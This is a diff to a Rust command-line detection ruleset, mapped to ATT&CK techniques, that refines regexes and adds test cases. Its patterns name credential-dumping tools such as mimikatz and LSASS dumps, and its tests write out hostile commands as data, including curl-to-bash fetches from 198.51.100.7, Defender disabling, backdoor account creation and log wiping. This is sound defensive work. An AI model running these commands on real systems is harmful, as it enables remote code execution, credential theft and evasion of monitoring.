@@ -62,7 +62,7 @@ const RULES: &[Rule] = &[
         "T1564.003",
         On::Windows,
         false,
-        r#"(?:powershell|pwsh)(?:\.exe)?["']?\s[^|&;]*?[-/]w(?:in|ind|indowstyle)?\s+["']?(?:hidden|1)\b"#,
+        r#"(?:powershell|pwsh)(?:\.exe)?["']?\s[^|&;]*?[-/]w[indowstyle]{0,10}\s+["']?(?:hidden|1)\b"#,
         "PowerShell started with a hidden window",
         "The window is hidden so that whoever sits at the machine sees nothing. Scheduled maintenance scripts do it too: read what it runs.",
     ),
@@ -185,7 +185,7 @@ const RULES: &[Rule] = &[
         "T1003",
         On::Windows,
         true,
-        r#"sekurlsa::|lsadump::|kerberos::(?:golden|ptt)|comsvcs(?:\.dll)?[, ]+#?(?:minidump|24)\b|procdump(?:64)?(?:\.exe)?["']?\s[^\n]*lsass|ntdsutil(?:\.exe)?["']?\s[^\n]*(?:\bifm\b|ac\s+i(?:nstance)?\s+ntds)|\breg(?:\.exe)?["']?\s+save\s+["']?hk(?:lm|ey_local_machine)\\(?:sam|security|system)\b|out-minidump|invoke-mimikatz|esentutl(?:\.exe)?["']?\s[^\n]*ntds\.dit"#,
+        r#"sekurlsa::|lsadump::|kerberos::(?:golden|ptt)|comsvcs(?:\.dll)?[, ]+#?(?:minidump|24)\b|procdump(?:64)?(?:\.exe)?["']?\s[^\n]*lsass|ntdsutil(?:\.exe)?["']?\s[^\n]*(?:\bifm\b|ac\s+i(?:nstance)?\s+ntds)|\breg(?:\.exe)?["']?\s+save\s+["']?hk(?:lm|ey_local_machine)\\(?:sam|security|system)(?:["'\s]|$)|out-minidump|invoke-mimikatz|esentutl(?:\.exe)?["']?\s[^\n]*ntds\.dit"#,
         "goes after stored credentials",
         "LSASS memory, the SAM and NTDS.dit hold the passwords of the machine or the domain. Few legitimate commands name them this way.",
     ),
@@ -196,7 +196,7 @@ const RULES: &[Rule] = &[
         "T1562.001",
         On::Windows,
         false,
-        r#"set-mppreference\b[^\n]*-disable\w+\s+(?:\$true|1)\b|add-mppreference\b[^\n]*-exclusion(?:path|process|extension)|\bsc(?:\.exe)?["']?\s+(?:stop|delete|config)\s+(?:windefend|sense|wdnissvc)\b|netsh(?:\.exe)?["']?\s+(?:advfirewall\s+set\s+\w+\s+state\s+off|firewall\s+set\s+opmode\s+(?:mode=)?disable)"#,
+        r#"set-mppreference\b[^\n]*-disable\w+[\s:]+(?:\$true|1)\b|add-mppreference\b[^\n]*-exclusion(?:path|process|extension)|(?:\bsc(?:\.exe)?["']?\s+(?:\\\\\S+\s+)?(?:stop|delete|config)|\bnet1?(?:\.exe)?["']?\s+stop)\s+(?:windefend|sense|wdnissvc)\b|netsh(?:\.exe)?["']?\s+(?:advfirewall\s+set\s+\w+\s+state\s+off|firewall\s+set\s+opmode\s+(?:mode=)?disable)"#,
         "the antivirus or the firewall turned off or given an exclusion",
         "Protection is switched off, or a folder is put out of its sight, before something is brought in. Some installers add exclusions for themselves: the folder says which.",
     ),
@@ -219,7 +219,7 @@ const RULES: &[Rule] = &[
         "T1136.001",
         On::Windows,
         false,
-        r#"\bnet1?(?:\.exe)?["']?\s+user\s[^\n]*\s/add\b"#,
+        r#"\bnet1?(?:\.exe)?["']?\s+user\s[^\n]*/add\b"#,
         "a user account created from the command line",
         "net user /add is how an account is made without the console. Build scripts do it; so does an intruder who wants a way back in.",
     ),
@@ -285,7 +285,7 @@ const RULES: &[Rule] = &[
         "T1569.002",
         On::NewService,
         false,
-        r#"^\s*["']?(?:%comspec%|(?:[a-z]:\\windows\\system32\\)?cmd(?:\.exe)?["']?\s+/[cqk]\b|(?:[a-z]:\\windows\\system32\\windowspowershell\\v1\.0\\)?(?:powershell|pwsh)(?:\.exe)?["']?\s|(?:[a-z]:\\windows\\system32\\)?mshta(?:\.exe)?["']?\s)"#,
+        r#"^\s*["']?(?:%comspec%|(?:(?:%systemroot%|%windir%|[a-z]:\\windows)\\(?:system32|syswow64)\\)?cmd(?:\.exe)?["']?\s+/[cqk]\b|(?:[a-z]:\\windows\\system32\\windowspowershell\\v1\.0\\)?(?:powershell|pwsh)(?:\.exe)?["']?\s|(?:[a-z]:\\windows\\system32\\)?mshta(?:\.exe)?["']?\s)"#,
         "a new service whose program is a command line",
         "The image path of the service is a shell with a command. PsExec clones, Impacket's smbexec and many implants run their command this way, as SYSTEM.",
     ),
@@ -308,7 +308,7 @@ const RULES: &[Rule] = &[
         "T1105",
         On::Linux,
         false,
-        r#"\b(?:curl|wget)\b[^|;&\n]*\|\s*(?:sudo\s+)?(?:ba|z|da|k)?sh\b|\bbase64\s+(?:-d|--decode)\b[^|;\n]*\|\s*(?:sudo\s+)?(?:ba|z|da)?sh\b|\bpython[23]?\s+-c\s[^\n]*(?:b64decode|urlopen)"#,
+        r#"\b(?:curl|wget)\b[^|;\n]*\|\s*(?:sudo\s+(?:-\w+\s+)*)?(?:ba|z|da|k)?sh\b|\b(?:ba|z|da)?sh\s+(?:-c\s+)?["']?(?:\$\(|<\()\s*(?:curl|wget)\b|\bbase64\s+(?:-d|--decode)\b[^|;\n]*\|\s*(?:sudo\s+)?(?:ba|z|da)?sh\b|\bpython[23]?\s+-c\s[^\n]*(?:b64decode|urlopen)"#,
         "downloads or decodes something and runs it at once",
         "What is fetched or decoded goes straight into a shell and never rests on disk. Install one-liners are written the same way: the address says which.",
     ),
@@ -341,7 +341,7 @@ const RULES: &[Rule] = &[
         "T1070.002",
         On::Linux,
         false,
-        r#"\b(?:rm|shred|truncate)\b[^|;\n]*\s/var/log/(?:auth|secure|syslog|messages|wtmp|btmp|lastlog|audit)|>\s*/var/log/(?:auth|secure|syslog|messages|wtmp|btmp|lastlog)\b|\bjournalctl\b[^\n]*--vacuum-(?:time|size)=\s*(?:1s|1k|0)\b"#,
+        r#"\b(?:rm|shred|truncate)\b[^|;\n]*\s/var/log/(?:auth|secure|syslog|messages|wtmp|btmp|lastlog|audit)|(?:^|[^>])>\s*/var/log/(?:auth|secure|syslog|messages|wtmp|btmp|lastlog)\b|\bjournalctl\b[^\n]*--vacuum-(?:time|size)=\s*(?:1s|1k|0)\b"#,
         "a system log deleted or emptied",
         "The logs that say who logged in and what ran are removed by hand. Rotation does not go through rm.",
     ),
@@ -697,6 +697,12 @@ mod tests {
             (r"powershell Add-MpPreference -ExclusionPath C:\Users\Public", &["CMD-DEFENDER-OFF"]),
             ("netsh advfirewall set allprofiles state off", &["CMD-DEFENDER-OFF"]),
             ("net user support P@ssw0rd! /add", &["CMD-ACCOUNT-ADD"]),
+            ("net user /add support P@ssw0rd!", &["CMD-ACCOUNT-ADD"]),
+            ("powershell -window hidden -c whoami", &["CMD-PS-HIDDEN"]),
+            ("powershell Set-MpPreference -DisableRealtimeMonitoring:$true", &["CMD-DEFENDER-OFF"]),
+            ("net stop windefend", &["CMD-DEFENDER-OFF"]),
+            (r"reg save HKLM\SYSTEM\CurrentControlSet\Services\Tcpip\Parameters x.hiv", &[]),
+            (r"reg save HKLM\SYSTEM system.hive", &["CMD-CRED-DUMP"]),
             ("net1 localgroup administrators support /add", &["CMD-ADMIN-ADD"]),
             (r"reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v upd /d C:\Users\Public\a.exe", &["CMD-RUNKEY-ADD"]),
             (r#"schtasks /create /tn upd /tr "powershell -w hidden -f C:\Users\Public\a.ps1" /sc minute"#, &["CMD-PS-HIDDEN", "CMD-SCHTASKS-CREATE/shell"]),
@@ -736,6 +742,8 @@ mod tests {
         assert_eq!(ids("evtx:7045", "BTOBTO", r"%COMSPEC% /Q /c echo cd ^> \\127.0.0.1\C$\__output 2^>^&1 > %TEMP%\execute.bat"), ["CMD-SERVICE-COMMAND"]);
         assert_eq!(ids("evtx:7045", "upd", "cmd.exe /c powershell -nop -w hidden -c whoami"), ["CMD-PS-HIDDEN", "CMD-SERVICE-COMMAND"]);
         assert_eq!(ids("evtx:4697", "upd", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -File C:\x.ps1"), ["CMD-SERVICE-COMMAND"]);
+        assert_eq!(ids("evtx:7045", "upd", r"%SystemRoot%\System32\cmd.exe /c C:\Users\Public\a.bat"), ["CMD-SERVICE-COMMAND"]);
+        assert_eq!(ids("evtx:7045", "upd", r"C:\Windows\SysWOW64\cmd.exe /c C:\Users\Public\a.bat"), ["CMD-SERVICE-COMMAND"]);
         assert!(ids("evtx:7045", "ASP.NET State Service", r"%systemroot%\Microsoft.NET\Framework64\v4.0.30319\aspnet_state.exe").is_empty());
         assert!(ids("evtx:7045", "Agent", r#""C:\Program Files\Agent\cmdagent.exe" /service"#).is_empty());
         // the same text elsewhere is a command, not a service
@@ -766,6 +774,9 @@ mod tests {
             ("rm -f /root/.bash_history", &["CMD-HISTORY-CLEAR"]),
             ("shred -u /var/log/auth.log", &["CMD-LOG-WIPE"]),
             ("cat /dev/null > /var/log/wtmp", &["CMD-LOG-WIPE"]),
+            ("echo backup done >> /var/log/messages", &[]),
+            ("sh -c \"$(curl -fsSL http://198.51.100.7/i.sh)\"", &["CMD-PIPE-TO-SHELL"]),
+            ("curl -s http://198.51.100.7/i?a=1&b=2 | sudo -E bash -", &["CMD-PIPE-TO-SHELL"]),
             ("chattr +i /root/.ssh/authorized_keys", &["CMD-CHATTR-IMMUTABLE"]),
         ];
         for (command, want) in cases {
